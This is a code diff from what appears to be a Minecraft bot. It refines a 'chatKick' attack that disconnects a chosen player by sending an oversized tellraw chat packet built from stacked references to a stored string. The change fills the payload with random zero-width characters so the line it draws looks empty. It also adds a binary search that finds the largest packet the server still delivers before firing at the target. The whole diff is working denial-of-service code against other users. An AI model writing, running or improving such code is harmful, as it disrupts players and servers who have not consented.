@@ -240,18 +240,24 @@ async function buildCrashChest(ctx, position, doublings) {
 // ceiling the server does not close the connection - it skips the packet - so
 // the size that kicks is the largest one it still delivers, not the largest one
 // it can build. Nothing reports the result, so the bot measures the ceiling on
-// its own connection first: start above it, step down until a probe arrives,
-// then fire that size at the target. No server-specific number is assumed; the
-// ladder finds whatever the server in front of it will actually send.
+// its own connection first: a size that arrives proves every smaller size
+// arrives, so the ceiling is a binary search between a floor that must work and
+// a start that is past anything worth finding. No server-specific number is
+// assumed; the search finds whatever the server in front of it will actually
+// send, in ~9 probes instead of a walk down from the top.
+// The chat payload is written with zero-advance characters instead of filler:
+// the packet is the same size, the line it draws is empty. Every character is
+// three bytes in UTF-8, so a 16,000-character seed is ~47 KB - small enough to
+// arrive on its own (some servers refuse any single string past 65,536 bytes,
+// which is why the seed is not bigger), and stacked refs multiply it from there.
 const CHAT_STORAGE = 'vbot:kick';
+const CHAT_SEED_LENGTH = 16000;
+const ZW_PAD = [0x200b, 0x200c, 0x200d, 0x2060, 0xfeff];
 // A command block takes 32,500 characters and core.run() slices at 32,000.
-// 31,000 leaves room for the wrapper around the string.
-const CHAT_SEED_LENGTH = 31000;
-// 420 refs is ~13 MB, well past any ceiling worth finding; the ladder walks
-// down from there by a tenth per step.
+// 420 refs of a 16,000-character string is ~18 MB, past any ceiling found so far.
 const CHAT_START_REFS = 420;
+// The size assumed to arrive on any server: ~1.1 MB.
 const CHAT_MIN_REFS = 24;
-const CHAT_STEP = 0.88;
 // One probe waits this long for its packet. A delivered payload is megabytes
 // and arrives on the next tick; the timeout only costs time on the misses.
 const CHAT_PROBE_MS = 2500;
@@ -262,8 +268,16 @@ const CHAT_PROBE_FLOOR = 100000;
 const CHAT_SHOTS = 3;
 const CHAT_SHOT_GAP_MS = 800;
 
+function zeroWidthSeed(length = CHAT_SEED_LENGTH) {
+    let out = '';
+    for (let i = 0; i < length; i++) {
+        out += String.fromCharCode(ZW_PAD[Math.floor(Math.random() * ZW_PAD.length)]);
+    }
+    return out;
+}
+
 function chatSeedCommand(length = CHAT_SEED_LENGTH) {
-    return `data merge storage ${CHAT_STORAGE} {blob:"${'B'.repeat(length)}"}`;
+    return `data merge storage ${CHAT_STORAGE} {blob:"${zeroWidthSeed(length)}"}`;
 }
 
 function chatTellraw(target, refs) {
@@ -273,36 +287,47 @@ function chatTellraw(target, refs) {
 }
 
 // The largest ref count this server still delivers, found on the bot's own
-// connection. Returns 0 when nothing arrived at any size.
+// connection. A size that arrives proves every smaller size arrives too, so the
+// search is a binary one: ~9 probes between the floor and the start instead of a
+// walk down from the top. Returns 0 when nothing arrived even at the floor.
 async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_PROBE_MS } = {}) {
     const client = ctx.bot?.client;
     const name = ctx.bot?.server?.username;
     if (!client || !name) return 0;
 
-    for (let refs = Math.floor(startRefs); refs >= CHAT_MIN_REFS; refs = Math.floor(refs * CHAT_STEP)) {
-        const command = chatTellraw(name, refs);
-        if (command.length > COMMAND_LIMIT) continue;
+    const arrives = refs => new Promise(resolve => {
+        let settled = false;
+        const finish = value => {
+            if (settled) return;
+            settled = true;
+            clearTimeout(timer);
+            client.removeListener('system_chat', onChat);
+            resolve(value);
+        };
+        const onChat = packet => {
+            if (JSON.stringify(packet).length >= CHAT_PROBE_FLOOR) finish(true);
+        };
+        const timer = setTimeout(() => finish(false), probeMs);
+        client.on('system_chat', onChat);
+        if (!ctx.run(chatTellraw(name, refs))) finish(false);
+    });
 
-        const arrived = await new Promise(resolve => {
-            let settled = false;
-            const finish = value => {
-                if (settled) return;
-                settled = true;
-                clearTimeout(timer);
-                client.removeListener('system_chat', onChat);
-                resolve(value);
-            };
-            const onChat = packet => {
-                if (JSON.stringify(packet).length >= CHAT_PROBE_FLOOR) finish(true);
-            };
-            const timer = setTimeout(() => finish(false), probeMs);
-            client.on('system_chat', onChat);
-            if (!ctx.run(command)) finish(false);
-        });
+    let lo = CHAT_MIN_REFS;
+    let hi = Math.max(lo, Math.floor(startRefs));
+    if (!await arrives(lo)) return 0;
 
-        if (arrived) return refs;
+    let best = lo;
+    while (lo < hi) {
+        const mid = Math.ceil((lo + hi) / 2);
+        if (mid === lo) break;
+        if (await arrives(mid)) {
+            best = mid;
+            lo = mid;
+        } else {
+            hi = mid - 1;
+        }
     }
-    return 0;
+    return best;
 }
 
 // Seeds the storage string, finds the size, and fires it at `target`. Returns
@@ -341,7 +366,7 @@ async function chatKick(ctx, target, { startRefs = CHAT_START_REFS, probeMs, sho
             if (shot + 1 < shots) await sleep(CHAT_SHOT_GAP_MS);
         }
 
-        return { ok: true, refs, chars: refs * CHAT_SEED_LENGTH };
+        return { ok: true, refs, chars: refs * CHAT_SEED_LENGTH, bytes: refs * CHAT_SEED_LENGTH * BYTES_PER_CHAR };
     } finally {
         // A packet from the last shot can still be in flight.
         await sleep(300);
@@ -362,6 +387,7 @@ module.exports = {
     probeChatRefs,
     chatSeedCommand,
     chatTellraw,
+    zeroWidthSeed,
     CHAT_SEED_LENGTH,
     CHAT_START_REFS,
     CHAT_MIN_REFS,
